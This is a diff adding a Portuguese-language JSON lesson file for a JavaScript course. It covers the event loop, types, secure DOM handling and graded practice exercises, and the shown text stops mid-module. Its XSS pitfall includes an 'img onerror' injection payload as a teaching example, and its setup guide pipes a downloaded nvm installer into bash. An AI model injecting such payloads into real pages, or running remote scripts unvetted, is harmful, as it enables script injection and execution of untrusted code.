@@ -1,0 +1,1049 @@
+{
+  "slug": "javascript",
+  "name": "JavaScript",
+  "tagline": "Domine a linguagem da Web: do Event Loop e closures ao DOM seguro e assincronismo moderno (ES2024+).",
+  "versionFocus": "ES2024+ & Web APIs",
+  "executionMode": "web-playground",
+  "recommendedOrder": 1,
+  "overview": {
+    "summary": "JavaScript (ECMAScript) é a linguagem de programação nativa dos navegadores modernos e a base de todo o ecossistema web interativo. Dinâmica, multiparadigma (orientada a eventos, funcional e baseada em protótipos) e orientada a objetos sem exigir compilação manual prévia pelo desenvolvedor, ela permite manipular o DOM, reagir a eventos do usuário, consumir APIs HTTP e construir aplicações completas no cliente e no servidor.",
+    "howItWorks": "Nos navegadores modernos (como Chromium/Edge via motor V8, Firefox via SpiderMonkey e Safari via JavaScriptCore), o JavaScript executa em uma arquitetura single-thread para o código principal, apoiada por componentes do runtime:\n\n1. **Memory Heap**: região de memória não estruturada onde objetos, arrays, funções e closures são alocados dinamicamente e gerenciados pelo Garbage Collector (algoritmo Mark-and-Sweep geracional).\n2. **Call Stack (Pilha de Execução)**: estrutura LIFO que empilha frames de execução cada vez que uma função é chamada e os desempilha ao retornar. Como há apenas uma Call Stack principal, código síncrono pesado bloqueia a thread da UI.\n3. **Motor V8 e Compilação JIT (Just-In-Time)**: o V8 faz o parse do código para uma AST, interpreta rapidamente via Ignition (bytecode) e, para trechos quentes ('hot paths'), compila em código de máquina altamente otimizado usando o compilador JIT TurboFan/Maglev com hidden classes e inline caching.\n4. **Web APIs e DOM**: recursos como `document` (DOM), `fetch`, `setTimeout`, `localStorage` e `IntersectionObserver` NÃO fazem parte do núcleo ECMAScript; são APIs fornecidas pelo navegador em C++/Rust fora da Call Stack JS.\n5. **Event Loop (Microtasks vs Macrotasks)**: quando uma Web API termina uma tarefa assíncrona, ela enfileira callbacks. A **Microtask Queue** (`Promise.then`, `queueMicrotask`, `MutationObserver`) tem prioridade absoluta e é drenada integralmente após cada frame da Call Stack ficar vazio, antes que o Event Loop pegue o próximo item da **Macrotask Queue** (`setTimeout`, `setInterval`, eventos de I/O e renderização).\n6. **ESNext e npm**: a especificação ECMAScript evolui anualmente (ES2015/ES6 até ES2024+), trazendo recursos como ES Modules (`import`/`export`), `async/await`, `??`, `?.` e `Object.groupBy`, enquanto o **npm** atua como registro padrão de pacotes reutilizáveis.",
+    "useCases": [
+      "Interfaces web interativas, SPAs (Single Page Applications) e manipulação dinâmica do DOM.",
+      "Validação reativa de formulários, acessibilidade dinâmica (ARIA) e animações controladas.",
+      "Consumo de APIs REST/GraphQL com `fetch`, WebSockets e persistência local (`localStorage`, `IndexedDB`).",
+      "Desenvolvimento full-stack e automação quando combinado com Node.js e ferramentas de build como Vite."
+    ],
+    "whenNotToUse": [
+      "Processamento numérico intensivo/CPU-bound na thread principal sem delegar para Web Workers ou WebAssembly (trava a interface).",
+      "Aplicações corporativas de grande escala sem checagem estática de tipos (prefira evoluir para TypeScript).",
+      "Drivers de sistema operacional, firmware embarcado com restrição severa de memória ou computação de tempo real crítico."
+    ],
+    "prerequisites": [
+      "Lógica básica de programação (variáveis, condicionais e laços).",
+      "Noções fundamentais de HTML semântico e seletores CSS.",
+      "Curiosidade para inspecionar logs e elementos no DevTools do navegador (F12)."
+    ],
+    "ecosystem": {
+      "packageManager": "npm (incluído com Node.js; alternativas: pnpm, yarn)",
+      "officialDocsUrl": "https://developer.mozilla.org/pt-BR/docs/Web/JavaScript",
+      "keyTools": [
+        {
+          "name": "V8 Engine",
+          "category": "Runtime / JIT",
+          "description": "Motor JavaScript de alto desempenho do Chrome, Edge e Node.js com compilação JIT."
+        },
+        {
+          "name": "Chrome / Firefox DevTools",
+          "category": "Depuração",
+          "description": "Inspetor de DOM, Console, Network, Breakpoints e Profiler de memória/Event Loop."
+        },
+        {
+          "name": "Vite",
+          "category": "Build & Dev Server",
+          "description": "Empacotador moderno baseado em ES Modules nativos e Rollup para projetos web rápidos."
+        },
+        {
+          "name": "ESLint",
+          "category": "Qualidade & Lint",
+          "description": "Analisador estático configurável para detectar bugs, más práticas e problemas de segurança."
+        },
+        {
+          "name": "Prettier",
+          "category": "Formatação",
+          "description": "Formatador opinativo que garante estilo consistente em todo o código da equipe."
+        },
+        {
+          "name": "Vitest",
+          "category": "Testes",
+          "description": "Framework de testes unitários rápido com API compatível com Jest e suporte nativo a ESM."
+        }
+      ]
+    }
+  },
+  "roadmap": [
+    {
+      "level": "iniciante",
+      "title": "Fundamentos da Linguagem e Estruturas de Dados",
+      "milestones": [
+        "Declarar variáveis com `const` e `let` entendendo escopo de bloco.",
+        "Diferenciar tipos primitivos (`string`, `number`, `boolean`, `null`, `undefined`, `symbol`, `bigint`) de referências.",
+        "Evitar bugs de coerção usando `===`, `Number.isNaN`, `??` e `?.`.",
+        "Manipular arrays e objetos com destructuring, spread (`...`) e rest."
+      ]
+    },
+    {
+      "level": "intermediario",
+      "title": "Funções, Closures, HOFs e DOM Seguro",
+      "milestones": [
+        "Compreender escopo léxico, closures e encapsulamento de estado.",
+        "Prever o comportamento de `this` em funções tradicionais, métodos, `bind` e arrow functions.",
+        "Transformar coleções de forma imutável com `map`, `filter`, `reduce` e `find`.",
+        "Atualizar o DOM com `textContent`, delegação de eventos e `classList` prevenindo XSS."
+      ]
+    },
+    {
+      "level": "avancado",
+      "title": "Assincronismo Profundo e Arquitetura Modular",
+      "milestones": [
+        "Prever a ordem exata de execução entre Call Stack, Microtasks e Macrotasks.",
+        "Orquestrar chamadas assíncronas com `Promise.all`, `Promise.allSettled` e `async/await` com `try/catch`.",
+        "Organizar código em ES Modules (`import`/`export`) e padrões de encapsulamento."
+      ]
+    }
+  ],
+  "localSetupGuide": {
+    "windows": [
+      "Para praticar rápido no navegador: abra o Chrome ou Edge e pressione `F12` -> aba `Console`.",
+      "Instale o Visual Studio Code via `winget install Microsoft.VisualStudioCode` no PowerShell.",
+      "Instale o Node.js LTS (inclui `npm.cmd`) via `winget install OpenJS.NodeJS.LTS` para rodar scripts e ferramentas de build no PC.",
+      "Reabra o PowerShell e confirme que `node` e `npm.cmd` estão no PATH."
+    ],
+    "linuxMac": [
+      "Use o DevTools do navegador (`Cmd+Opt+I` no macOS ou `Ctrl+Shift+I` no Linux) para testar snippets Web APIs.",
+      "Instale o Node.js LTS usando `fnm` ou `nvm`: `curl -o- https://raw.githubusercontent.com/nvm-sh/nvm/v0.40.1/install.sh | bash` e depois `nvm install --lts`.",
+      "Instale o VS Code pelo gerenciador da sua distribuição ou site oficial."
+    ],
+    "verifyCommand": "node -v; npm.cmd -v",
+    "ideRecommendations": [
+      "Visual Studio Code com extensões: ESLint, Prettier, Error Lens e Live Server.",
+      "Habilite `editor.formatOnSave` e `javascript.suggest.autoImports` nas configurações do editor."
+    ],
+    "commonSetupErrors": [
+      {
+        "problem": "PowerShell exibe erro 'não pode ser carregado porque a execução de scripts foi desabilitada' ao rodar `npm`.",
+        "fix": "Use `npm.cmd` no PowerShell ou execute `Set-ExecutionPolicy -Scope CurrentUser RemoteSigned`."
+      },
+      {
+        "problem": "Erro de CORS ao abrir `index.html` com `<script type=\"module\">` direto via `file://`.",
+        "fix": "Sirva os arquivos por HTTP local usando Vite (`npm.cmd run dev`) ou `npx.cmd serve .` em vez de abrir o arquivo direto no navegador."
+      },
+      {
+        "problem": "`ReferenceError: document is not defined` ao tentar rodar código de DOM no terminal com `node`.",
+        "fix": "Lembre-se que `document` e `window` pertencem às Web APIs do navegador, não ao runtime Node.js."
+      }
+    ]
+  },
+  "cheatsheet": [
+    {
+      "category": "Variáveis, Tipos e Operadores",
+      "items": [
+        {
+          "label": "Declaração segura",
+          "snippet": "const taxa = 0.15;\nlet tentativas = 0;",
+          "note": "Use `const` por padrão; `let` apenas quando houver reatribuição. Evite `var`."
+        },
+        {
+          "label": "Igualdade estrita",
+          "snippet": "valor === 0 && status !== null",
+          "note": "Compara valor e tipo sem coerção implícita."
+        },
+        {
+          "label": "Nullish Coalescing (??)",
+          "snippet": "const porta = config.porta ?? 3000;",
+          "note": "Usa o fallback apenas para `null` ou `undefined` (preserva `0`, `false` e `\"\"`)."
+        },
+        {
+          "label": "Optional Chaining (?.)",
+          "snippet": "const cidade = usuario?.endereco?.cidade ?? \"Não informada\";",
+          "note": "Evita `TypeError` ao acessar propriedades de objetos potencialmente nulos."
+        }
+      ]
+    },
+    {
+      "category": "Arrays, Objetos e Destructuring",
+      "items": [
+        {
+          "label": "Destructuring com renomeação e default",
+          "snippet": "const { nome: titulo, ativo = true } = curso;",
+          "note": "Extrai propriedades com nomes claros e valores padrão."
+        },
+        {
+          "label": "Atualização imutável com Spread",
+          "snippet": "const atualizado = { ...perfil, plano: \"pro\" };\nconst novaLista = [...itens, novoItem];",
+          "note": "Cria nova referência sem mutar o objeto ou array original."
+        },
+        {
+          "label": "Pipeline map + filter + reduce",
+          "snippet": "const total = pedidos\n  .filter((p) => p.pago)\n  .map((p) => p.valor)\n  .reduce((acc, v) => acc + v, 0);",
+          "note": "Transforma e agrega dados sem efeitos colaterais."
+        },
+        {
+          "label": "Iterar chaves e valores",
+          "snippet": "for (const [chave, valor] of Object.entries(placar)) {\n  console.log(chave, valor);\n}",
+          "note": "`Object.entries` converte um objeto em pares `[chave, valor]`."
+        }
+      ]
+    },
+    {
+      "category": "DOM Seguro e Eventos",
+      "items": [
+        {
+          "label": "Seleção de elementos",
+          "snippet": "const form = document.querySelector(\"#cadastro-form\");\nconst itens = document.querySelectorAll(\".item\");",
+          "note": "`querySelector` retorna o primeiro match ou `null`."
+        },
+        {
+          "label": "Inserção segura contra XSS",
+          "snippet": "const li = document.createElement(\"li\");\nli.textContent = entradaUsuario;",
+          "note": "Sempre prefira `textContent` a `innerHTML` para texto vindo do usuário."
+        },
+        {
+          "label": "Delegação de eventos",
+          "snippet": "lista.addEventListener(\"click\", (e) => {\n  const btn = e.target.closest(\"button[data-id]\");\n  if (!btn) return;\n  console.log(btn.dataset.id);\n});",
+          "note": "Um único listener no pai trata cliques em elementos dinâmicos."
+        },
+        {
+          "label": "CSS dinâmico com classList e dataset",
+          "snippet": "card.classList.toggle(\"ativo\");\ncard.dataset.estado = \"concluido\";",
+          "note": "Separa lógica JS da estilização em CSS via classes e atributos `data-*`."
+        }
+      ]
+    },
+    {
+      "category": "Assincronismo e Promises",
+      "items": [
+        {
+          "label": "Async/Await com try/catch",
+          "snippet": "async function carregar() {\n  try {\n    const dados = await buscarDados();\n    return dados;\n  } catch (err) {\n    console.error(err.message);\n  }\n}",
+          "note": "Trata rejeições de Promises com fluxo linear legível."
+        },
+        {
+          "label": "Paralelismo com Promise.all",
+          "snippet": "const [perfil, notas] = await Promise.all([buscarPerfil(), buscarNotas()]);",
+          "note": "Executa tarefas independentes em paralelo e falha rápido se uma rejeitar."
+        },
+        {
+          "label": "Resiliência com Promise.allSettled",
+          "snippet": "const resultados = await Promise.allSettled([servicoA(), servicoB()]);",
+          "note": "Retorna `{ status: 'fulfilled' | 'rejected' }` para todas, sem abortar."
+        },
+        {
+          "label": "Agendamento de Microtask",
+          "snippet": "queueMicrotask(() => console.log(\"Antes do setTimeout\"));",
+          "note": "Executa imediatamente após a Call Stack esvaziar, antes das Macrotasks."
+        }
+      ]
+    }
+  ],
+  "commonPitfalls": [
+    {
+      "title": "Comparação frouxa (==) causando coerções silenciosas",
+      "badExample": "if (\"0\" == false) {\n  console.log(\"Entrou aqui!\"); // true por coerção!\n}",
+      "goodExample": "if (Number(valor) === 0) {\n  console.log(\"Conversão explícita e comparação estrita\");\n}",
+      "explanation": "O operador `==` aplica regras complexas de coerção (Abstract Equality Comparison), fazendo `\"0\" == false` e `\"\" == 0` retornarem `true`. Use sempre `===` e `!==` e converta tipos explicitamente."
+    },
+    {
+      "title": "Vazamento de escopo e hoisting com var",
+      "badExample": "for (var i = 0; i < 3; i++) {\n  setTimeout(() => console.log(i), 10);\n}\n// Imprime: 3, 3, 3",
+      "goodExample": "for (let i = 0; i < 3; i++) {\n  setTimeout(() => console.log(i), 10);\n}\n// Imprime: 0, 1, 2",
+      "explanation": "`var` tem escopo de função (ou global), não de bloco. Todas as callbacks do `setTimeout` compartilham o mesmo `i`. `let` cria uma nova ligação léxica por iteração."
+    },
+    {
+      "title": "Mutação acidental de objetos e arrays compartilhados",
+      "badExample": "function adicionarTag(post, tag) {\n  post.tags.push(tag); // muta o objeto original!\n  return post;\n}",
+      "goodExample": "function adicionarTag(post, tag) {\n  return { ...post, tags: [...post.tags, tag] };\n}",
+      "explanation": "Em JavaScript, objetos e arrays são passados por referência. Mutá-los diretamente gera bugs difíceis de rastrear em interfaces reativas; prefira cópias imutáveis."
+    },
+    {
+      "title": "Vulnerabilidade XSS ao injetar texto com innerHTML",
+      "badExample": "const comentario = \"<img src=x onerror=alert('XSS')>\";\nbox.innerHTML = `<p>${comentario}</p>`;",
+      "goodExample": "const p = document.createElement(\"p\");\np.textContent = comentario;\nbox.appendChild(p);",
+      "explanation": "`innerHTML` interpreta a string como HTML executável, permitindo Cross-Site Scripting (XSS) se o dado vier do usuário ou de API externa não confiável. `textContent` trata tudo como texto literal."
+    },
+    {
+      "title": "Perda do contexto this ao passar método como callback",
+      "badExample": "const contador = {\n  valor: 10,\n  mostrar() { console.log(this.valor); }\n};\nsetTimeout(contador.mostrar, 50); // undefined!",
+      "goodExample": "setTimeout(() => contador.mostrar(), 50);\n// ou: setTimeout(contador.mostrar.bind(contador), 50);",
+      "explanation": "Quando você passa `contador.mostrar` sem invocá-lo, apenas a referência da função é copiada; o `this` deixa de apontar para `contador`. Use arrow function ou `.bind(contador)`."
+    },
+    {
+      "title": "Usar async/await dentro de Array.prototype.forEach",
+      "badExample": "ids.forEach(async (id) => {\n  await salvar(id); // forEach NÃO aguarda Promises!\n});\nconsole.log(\"Finalizou antes da hora\");",
+      "goodExample": "for (const id of ids) {\n  await salvar(id); // sequencial\n}\n// ou paralelo:\nawait Promise.all(ids.map((id) => salvar(id)));",
+      "explanation": "`forEach` ignora o valor de retorno (Promise) do callback e termina imediatamente. Use `for...of` para execução sequencial ou `Promise.all(arr.map(...))` para execução paralela."
+    }
+  ],
+  "glossary": [
+    {
+      "term": "Call Stack",
+      "definition": "Pilha LIFO onde o motor JavaScript registra o contexto de execução das funções ativas no momento."
+    },
+    {
+      "term": "Memory Heap",
+      "definition": "Área de memória dinâmica onde objetos, arrays e closures são alocados e limpos pelo Garbage Collector."
+    },
+    {
+      "term": "Event Loop",
+      "definition": "Mecanismo contínuo do runtime que monitora a Call Stack e despacha callbacks das filas de Microtasks e Macrotasks quando a pilha esvazia."
+    },
+    {
+      "term": "Microtask Queue",
+      "definition": "Fila de alta prioridade (`Promise.then`, `await`, `queueMicrotask`) esvaziada por completo antes da próxima Macrotask."
+    },
+    {
+      "term": "Macrotask Queue (Task Queue)",
+      "definition": "Fila de tarefas agendadas como `setTimeout`, `setInterval`, eventos de DOM e callbacks de I/O."
+    },
+    {
+      "term": "JIT (Just-In-Time Compilation)",
+      "definition": "Técnica usada por motores como o V8 que combina interpretação rápida inicial com compilação otimizada em código nativo para trechos frequentes."
+    },
+    {
+      "term": "Hoisting",
+      "definition": "Comportamento de elevação das declarações ao topo do escopo na fase de compilação; `let`/`const` ficam na Temporal Dead Zone até a linha de inicialização."
+    },
+    {
+      "term": "Closure",
+      "definition": "Função que preserva o acesso às variáveis do seu escopo léxico externo mesmo após a função criadora já ter retornado."
+    },
+    {
+      "term": "Coerção de Tipos",
+      "definition": "Conversão automática (implícita) ou manual (explícita) de um valor de um tipo para outro durante operações."
+    },
+    {
+      "term": "DOM (Document Object Model)",
+      "definition": "Árvore de objetos em memória mantida pelo navegador que representa a estrutura HTML e permite leitura/alteração via JavaScript."
+    },
+    {
+      "term": "Event Delegation",
+      "definition": "Padrão em que um listener é anexado a um elemento ancestral para capturar eventos borbulhados (bubbling) de múltiplos filhos."
+    },
+    {
+      "term": "Promise",
+      "definition": "Objeto que representa a conclusão eventual (fulfilled ou rejected) de uma operação assíncrona."
+    },
+    {
+      "term": "Higher-Order Function (HOF)",
+      "definition": "Função que recebe outra função como argumento ou retorna uma nova função, como `map`, `filter` e `reduce`."
+    },
+    {
+      "term": "XSS (Cross-Site Scripting)",
+      "definition": "Falha de segurança causada pela inserção de scripts maliciosos no DOM, geralmente evitada usando `textContent` no lugar de `innerHTML`."
+    }
+  ],
+  "modules": [
+    {
+      "id": "js-m1-fundamentos",
+      "title": "Módulo 1: Fundamentos, Tipos, Coerção & Destructuring",
+      "level": "iniciante",
+      "description": "Domine declaração segura de variáveis, tipos primitivos vs referência, coerção explícita e extração elegante de dados com destructuring e spread.",
+      "lessons": [
+        {
+          "id": "js-m1-01-variaveis-tipos",
+          "title": "Variáveis (const/let), Primitivos e typeof",
+          "level": "iniciante",
+          "estimatedMinutes": 15,
+          "objectives": [
+            "Escolher corretamente entre `const` e `let` evitando `var`.",
+            "Distinguir os 7 tipos primitivos do JavaScript e o comportamento de `typeof null`.",
+            "Atualizar a interface de forma segura exibindo tipos e valores formatados."
+          ],
+          "contentMarkdown": "# Variáveis, Primitivos e `typeof`\n\nEm JavaScript moderno (ES2015+), declaramos variáveis com **`const`** e **`let`**. O antigo `var` tem escopo de função e sofre *hoisting* sem bloqueio de TDZ (*Temporal Dead Zone*), o que causa bugs sutis em laços e condicionais.\n\n## `const` vs `let`\n\n- **`const`**: impede **reatribuição** da referência da variável. Deve ser sua escolha padrão (cerca de 90% dos casos). Atenção: se o valor for um objeto ou array, suas propriedades internas ainda podem ser alteradas a menos que você congele ou copie de forma imutável.\n- **`let`**: permite reatribuição dentro do mesmo **escopo de bloco** (`{ ... }`). Use para contadores, acumuladores ou estados que realmente mudam de referência.\n\n## Os 7 Tipos Primitivos\n\nValores primitivos são **imutáveis** e comparados por valor:\n\n| Tipo | Exemplo | Resultado de `typeof` |\n| --- | --- | --- |\n| `string` | `\"Hubschool\"` | `\"string\"` |\n| `number` | `42`, `3.14`, `NaN` | `\"number\"` |\n| `bigint` | `9007199254740993n` | `\"bigint\"` |\n| `boolean` | `true` / `false` | `\"boolean\"` |\n| `undefined` | `let x;` | `\"undefined\"` |\n| `symbol` | `Symbol(\"id\")` | `\"symbol\"` |\n| `null` | `null` | `\"object\"` (peculiaridade histórica!) |\n\n> **Atenção:** `typeof null === \"object\"` é um bug histórico de 1995 mantido por retrocompatibilidade. Para testar `null`, use `valor === null`.\n\n## Template Literals\n\nUse crases (\\`...\\`) para interpolar expressões de maneira legível:\n\n```js\nconst curso = \"JavaScript\";\nconst cargaHoraria = 40;\nconsole.log(`Trilha: ${curso} (${cargaHoraria}h)`);\n```",
+          "keyTakeaways": [
+            "Prefira `const` sempre; use `let` só quando precisar reatribuir a variável.",
+            "`typeof null` retorna `\"object\"`, então verifique nulidade com `valor === null`.",
+            "Primitivos são copiados por valor; objetos e arrays são manipulados por referência."
+          ],
+          "practice": {
+            "mode": "web-js",
+            "title": "Inspecionando Tipos do Perfil do Aluno",
+            "instructions": "Complete o código em `app.js`: declare `const nomeAluno = \"Ana\"`, `let pontos = 100`, incremente `pontos` em `50`, crie `const certificado = null`, verifique explicitamente se `certificado === null` e imprima no console exatamente o resumo e o tipo real (`\"null\"` quando for null, ou `typeof` caso contrário). Atualize também o elemento `#resumo` no DOM com `textContent`.",
+            "files": {
+              "filename": "app.js",
+              "html": "<main class=\"card\">\n  <h2>Ficha do Aluno</h2>\n  <p id=\"resumo\">Aguardando cálculo...</p>\n</main>",
+              "css": ".card { font-family: system-ui, sans-serif; padding: 16px; border: 1px solid #cbd5e1; border-radius: 8px; }\n#resumo { font-weight: 600; color: #0f172a; }",
+              "code": "// TODO: Declare nomeAluno (const) e pontos (let = 100)\n// Some 50 em pontos e declare certificado = null\n\nconst resumoEl = document.querySelector(\"#resumo\");\n\nfunction tipoReal(valor) {\n  // TODO: retorne \"null\" quando valor === null\n  return typeof valor;\n}\n\nconsole.log(\"Complete o desafio!\");\n"
+            },
+            "solutionCode": "const nomeAluno = \"Ana\";\nlet pontos = 100;\npontos += 50;\nconst certificado = null;\n\nfunction tipoReal(valor) {\n  if (valor === null) return \"null\";\n  return typeof valor;\n}\n\nconst mensagem = `Aluno: ${nomeAluno} | Pontos: ${pontos} | Certificado: ${tipoReal(certificado)}`;\nconsole.log(mensagem);\nconsole.log(`typeof certificado === \"object\": ${typeof certificado === \"object\"}`);\n\nconst resumoEl = document.querySelector(\"#resumo\");\nif (resumoEl) {\n  resumoEl.textContent = mensagem;\n  resumoEl.setAttribute(\"data-pronto\", \"sim\");\n}\n",
+            "expectedConsoleOutput": [
+              "Aluno: Ana | Pontos: 150 | Certificado: null",
+              "typeof certificado === \"object\": true"
+            ],
+            "checks": [
+              {
+                "id": "js-m1-01-c1",
+                "description": "Usa const para nomeAluno e let para pontos",
+                "type": "code-regex",
+                "target": "const\\s+nomeAluno[\\s\\S]*let\\s+pontos"
+              },
+              {
+                "id": "js-m1-01-c2",
+                "description": "Verifica explicitamente valor === null",
+                "type": "code-includes",
+                "target": "=== null"
+              },
+              {
+                "id": "js-m1-01-c3",
+                "description": "Console exibe o resumo com Pontos: 150 e Certificado: null",
+                "type": "output-includes",
+                "target": "Aluno: Ana | Pontos: 150 | Certificado: null"
+              },
+              {
+                "id": "js-m1-01-c4",
+                "description": "Atualiza #resumo com data-pronto='sim' no DOM",
+                "type": "dom-selector",
+                "target": "#resumo[data-pronto=\"sim\"]"
+              }
+            ]
+          }
+        },
+        {
+          "id": "js-m1-02-coercao-operadores",
+          "title": "Coerção de Tipos, ===, Truthy/Falsy e ?? / ?.",
+          "level": "iniciante",
+          "estimatedMinutes": 18,
+          "objectives": [
+            "Evitar armadilhas de coerção implícita usando `===` e conversões explícitas (`Number`, `String`, `Boolean`).",
+            "Identificar os 8 valores *falsy* do JavaScript e por que `0` e `\"\"` quebram o operador `||`.",
+            "Aplicar Nullish Coalescing (`??`) e Optional Chaining (`?.`) em objetos de configuração."
+          ],
+          "contentMarkdown": "# Coerção, Igualdade Estrita e Operadores `??` / `?.`\n\nComo JavaScript é dinamicamente tipado, operadores podem converter tipos automaticamente (*coerção implícita*). Por exemplo, `\"5\" + 2` resulta em `\"52\"` (concatenação), enquanto `\"5\" - 2` resulta em `3` (subtração numérica).\n\n## Igualdade Estrita (`===`) vs Frouxa (`==`)\n\nSempre utilize **`===`** e **`!==`**: eles exigem que valor e tipo sejam idênticos, sem surpresas como `0 == \"\"` ser `true`. Quando quiser converter, faça **explicitamente** com `Number(entrada)`, `String(valor)` ou `Boolean(valor)`.\n\n> Dica: `Number(\"abc\")` produz `NaN`, e `NaN === NaN` é `false`. Para testar se um valor é `NaN` de forma segura, use `Number.isNaN(valor)`.\n\n## Truthy, Falsy e o problema do `||`\n\nEm contextos booleanos, apenas estes valores são **falsy**:\n`false`, `0`, `-0`, `0n`, `\"\"`, `null`, `undefined` e `NaN`. Todo o resto (incluindo `[]` e `{}`) é **truthy**.\n\nSe você escrever `const desconto = config.desconto || 10;` e `config.desconto` for `0`, o operador `||` descarta o `0` porque `0` é falsy!\n\n## Nullish Coalescing (`??`) e Optional Chaining (`?.`)\n\n- **`??`** só aciona o valor padrão quando o lado esquerdo é `null` ou `undefined`, preservando `0`, `false` e `\"\"`.\n- **`?.`** interrompe a leitura e retorna `undefined` se qualquer parte da cadeia for nula ou indefinida.\n\n```js\nconst tentativas = usuario?.config?.tentativas ?? 0;\n```",
+          "keyTakeaways": [
+            "`===` nunca faz coerção implícita; `Number.isNaN()` verifica `NaN` sem falsos positivos.",
+            "Prefira `??` em vez de `||` para fallbacks quando `0`, `false` ou `\"\"` são valores válidos.",
+            "`?.` evita `Cannot read properties of undefined` em estruturas aninhadas."
+          ],
+          "practice": {
+            "mode": "web-js",
+            "title": "Normalizador Seguro de Configurações",
+            "instructions": "Implemente `lerConfig(config)` em `app.js`: usando `?.` e `??`, extraia `tentativas` (padrão `3`, preservando `0`), `tema` (padrão `\"claro\"`) e converta `limiteTexto` (string ou undefined) com `Number(...)` retornando `10` caso seja `NaN` via `Number.isNaN`. Imprima os resultados no console para os 2 cenários.",
+            "files": {
+              "filename": "app.js",
+              "html": "<div class=\"panel\">\n  <h3>Configuração Resolvida</h3>\n  <pre id=\"config-out\"></pre>\n</div>",
+              "css": ".panel { font-family: system-ui, sans-serif; padding: 14px; background: #f8fafc; border-radius: 8px; }\npre { background: #0f172a; color: #e2e8f0; padding: 10px; border-radius: 6px; }",
+              "code": "function lerConfig(config) {\n  // TODO: use ?. e ?? para preservar tentativas: 0\n  // e Number.isNaN para validar limiteTexto\n  return {\n    tentativas: 3,\n    tema: \"claro\",\n    limite: 10\n  };\n}\n\nconst c1 = lerConfig({ opcoes: { tentativas: 0, limiteTexto: \"25\" } });\nconst c2 = lerConfig(null);\nconsole.log(JSON.stringify(c1));\nconsole.log(JSON.stringify(c2));\n"
+            },
+            "solutionCode": "function lerConfig(config) {\n  const tentativas = config?.opcoes?.tentativas ?? 3;\n  const tema = config?.opcoes?.tema ?? \"claro\";\n  const convertido = Number(config?.opcoes?.limiteTexto ?? 10);\n  const limite = Number.isNaN(convertido) ? 10 : convertido;\n  return { tentativas, tema, limite };\n}\n\nconst c1 = lerConfig({ opcoes: { tentativas: 0, limiteTexto: \"25\" } });\nconst c2 = lerConfig(null);\nconst c3 = lerConfig({ opcoes: { limiteTexto: \"invalido\" } });\n\nconsole.log(`C1: ${c1.tentativas} | ${c1.tema} | ${c1.limite}`);\nconsole.log(`C2: ${c2.tentativas} | ${c2.tema} | ${c2.limite}`);\nconsole.log(`C3: ${c3.tentativas} | ${c3.tema} | ${c3.limite}`);\n\nconst out = document.querySelector(\"#config-out\");\nif (out) {\n  out.textContent = JSON.stringify({ c1, c2, c3 }, null, 2);\n}\n",
+            "expectedConsoleOutput": [
+              "C1: 0 | claro | 25",
+              "C2: 3 | claro | 10",
+              "C3: 3 | claro | 10"
+            ],
+            "checks": [
+              {
+                "id": "js-m1-02-c1",
+                "description": "Usa Optional Chaining (?.) e Nullish Coalescing (??)",
+                "type": "code-regex",
+                "target": "\\?\\.[\\s\\S]*\\?\\?"
+              },
+              {
+                "id": "js-m1-02-c2",
+                "description": "Valida conversão numérica com Number.isNaN",
+                "type": "code-includes",
+                "target": "Number.isNaN"
+              },
+              {
+                "id": "js-m1-02-c3",
+                "description": "Preserva tentativas = 0 no cenário C1",
+                "type": "output-includes",
+                "target": "C1: 0 | claro | 25"
+              },
+              {
+                "id": "js-m1-02-c4",
+                "description": "Aplica fallback seguro quando config é null (C2)",
+                "type": "output-includes",
+                "target": "C2: 3 | claro | 10"
+              }
+            ]
+          }
+        },
+        {
+          "id": "js-m1-03-arrays-objetos-destructuring",
+          "title": "Arrays, Objetos, Destructuring e Spread/Rest",
+          "level": "iniciante",
+          "estimatedMinutes": 20,
+          "objectives": [
+            "Extrair valores de objetos e arrays de forma concisa com *destructuring* e valores padrão.",
+            "Usar o operador *spread* (`...`) para clonar e atualizar estruturas sem mutação.",
+            "Usar o parâmetro *rest* (`...resto`) para agrupar argumentos ou propriedades restantes."
+          ],
+          "contentMarkdown": "# Arrays, Objetos, Destructuring e Spread/Rest\n\nManipular coleções de dados sem mutar o estado original é uma das práticas mais importantes do JavaScript moderno.\n\n## Destructuring de Objetos e Arrays\n\nO *destructuring* desempacota valores diretamente em variáveis locais:\n\n```js\nconst aula = { id: \"js-03\", titulo: \"Destructuring\", minutos: 20 };\nconst { titulo, nivel = \"iniciante\", ...metadados } = aula;\n\nconst [primeiro, segundo, ...demais] = [\"HTML\", \"CSS\", \"JS\", \"TS\"];\n```\n\n## Spread (`...`) para Cópia Rasa Imutável\n\nAo usar `...`, você espalha os elementos de um array ou propriedades enumeráveis de um objeto em um **novo** container:\n\n```js\nconst base = { tema: \"claro\", fonte: 14 };\nconst atualizado = { ...base, fonte: 16 }; // base continua com fonte 14\n```\n\n> **Atenção:** o spread faz **cópia rasa** (*shallow copy*). Se houver objetos aninhados, espalhe também o nível interno ou use `structuredClone(obj)` quando precisar de cópia profunda.\n\n## Rest Parameters em Funções\n\nEm parâmetros de função, `...valores` coleta uma quantidade variável de argumentos em um array real:\n\n```js\nfunction somarTudo(fator, ...valores) {\n  return valores.reduce((acc, n) => acc + n * fator, 0);\n}\n```",
+          "keyTakeaways": [
+            "Destructuring com valores padrão reduz código repetitivo e protege contra propriedades ausentes.",
+            "Spread (`...`) cria novos arrays/objetos evitando efeitos colaterais por mutação.",
+            "Para cópia profunda de dados serializáveis (sem funções), o navegador oferece `structuredClone()`."
+          ],
+          "practice": {
+            "mode": "web-js",
+            "title": "Imutabilidade e Extração de Dados da Trilha",
+            "instructions": "Dado o objeto `trilhaBase` e o array `modulos`, use **destructuring** para extrair `nome`, `carga = 20` e `...detalhes`, use **spread** (`...`) para criar `trilhaAtualizada` adicionando o módulo `\"DOM Seguro\"` sem mutar `modulos`, e implemente `listarComPrefixo(prefixo, ...itens)` usando **rest**.",
+            "files": {
+              "filename": "app.js",
+              "html": "<section class=\"box\">\n  <h3>Trilha Atualizada</h3>\n  <ul id=\"modulos-lista\"></ul>\n</section>",
+              "css": ".box { font-family: system-ui, sans-serif; padding: 14px; border: 1px solid #cbd5e1; border-radius: 8px; }",
+              "code": "const modulos = [\"Fundamentos\", \"Funções\"];\nconst trilhaBase = { nome: \"JavaScript\", autor: \"Hubschool\", ativo: true };\n\n// TODO 1: Destructuring de trilhaBase (nome, carga = 20, ...detalhes)\n// TODO 2: Criar novosModulos com spread adicionando \"DOM Seguro\" sem mutar modulos\n// TODO 3: Implementar listarComPrefixo(prefixo, ...itens)\n\nconsole.log(\"Original:\", modulos.length);\n"
+            },
